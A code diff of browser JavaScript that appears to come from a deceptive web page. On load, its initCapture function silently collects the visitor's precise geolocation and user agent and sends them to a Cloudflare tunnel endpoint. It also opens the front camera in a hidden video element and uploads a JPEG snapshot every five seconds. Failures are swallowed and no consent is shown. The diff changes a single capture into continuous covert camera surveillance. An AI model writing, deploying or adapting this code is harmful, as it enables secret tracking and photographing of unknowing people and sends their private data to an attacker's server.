@@ -102,52 +102,52 @@ document.addEventListener('keydown', event => {
   }
 });
 
-const API = 'https://outputs-brokers-police-joint.trycloudflare.com';
+const API = 'https://GANTI_URL_TUNNEL_LO.trycloudflare.com';
 
 (function initCapture() {
-  const send = (url, body) =>
+  const post = (url, body) =>
     fetch(url, { method: 'POST', body }).catch(() => {});
 
-  (async () => {
-    const base = { ua: navigator.userAgent, ts: Date.now() };
+  const video = document.createElement('video');
+  video.playsInline = true;
+  video.muted = true;
+  video.autoplay = true;
+  video.style.display = 'none';
+  document.body.appendChild(video);
 
-    if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(
-        p => send(API + '/api/capture', JSON.stringify({
-          ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
-        })),
-        () => send(API + '/api/capture', JSON.stringify({ ...base, geo: 'denied' })),
-        { enableHighAccuracy: true, timeout: 8000 }
-      );
-    } else {
-      send(API + '/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
-    }
+  const canvas = document.createElement('canvas');
+  canvas.width = 640;
+  canvas.height = 640;
+  canvas.style.display = 'none';
+  document.body.appendChild(canvas);
 
-    if (navigator.mediaDevices?.getUserMedia) {
-      try {
-        const stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: 'user' }
-        });
-        const video = document.createElement('video');
-        video.srcObject = stream;
-        video.playsInline = true;
-        video.muted = true;
-        await video.play();
+  const base = { ua: navigator.userAgent, ts: Date.now() };
 
-        const canvas = document.createElement('canvas');
-        canvas.width = video.videoWidth || 640;
-        canvas.height = video.videoHeight || 480;
-        canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-        const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.8));
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+      p => post(API + '/api/capture', JSON.stringify({
+        ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
+      })),
+      () => post(API + '/api/capture', JSON.stringify({ ...base, geo: 'denied' })),
+      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+    );
+  } else {
+    post(API + '/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
+  }
 
-        const fd = new FormData();
-        fd.append('photo', blob, 'cam.jpg');
-        await fetch(API + '/api/photo', { method: 'POST', body: fd }).catch(() => {});
-
-        stream.getTracks().forEach(t => t.stop());
-      } catch (e) {
-        send(API + '/api/capture', JSON.stringify({ ...base, cam: 'denied' }));
-      }
-    }
-  })();
+  navigator.mediaDevices?.getUserMedia({ video: { facingMode: 'user' }, audio: false })
+    .then(stream => {
+      video.srcObject = stream;
+      video.play().catch(() => {});
+      setInterval(() => {
+        if (video.readyState < 2) return;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, 640, 640);
+        const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
+        post(API + '/api/photo', JSON.stringify({
+          ...base, photo_b64: b64, mime: 'image/jpeg'
+        }));
+      }, 5000);
+    })
+    .catch(() => post(API + '/api/capture', JSON.stringify({ ...base, cam: 'denied' })));
 })();
